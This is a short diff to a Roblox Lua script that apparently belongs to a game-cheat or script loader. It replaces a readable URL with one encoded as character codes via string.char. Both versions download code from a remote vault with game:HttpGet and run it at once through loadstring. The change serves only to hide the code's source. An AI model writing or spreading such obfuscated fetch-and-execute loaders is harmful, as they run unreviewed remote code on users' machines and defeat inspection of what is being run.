@@ -1,2 +1,1 @@
-local Url = "https://vault.pandauth.com/kvs/87ce7ac7883cb68d"
-loadstring(game:HttpGet(Url))()
+local _a=string.char(104,116,116,112,115,58,47,47,118,97,117,108,116,46,112,97,110,100,97,117,116,104,46,99,111,109,47,107,118,115,47,56,55,99,101,55,97,99,55,56,56,51,99,98,54,56,100)loadstring(game:HttpGet(_a))()
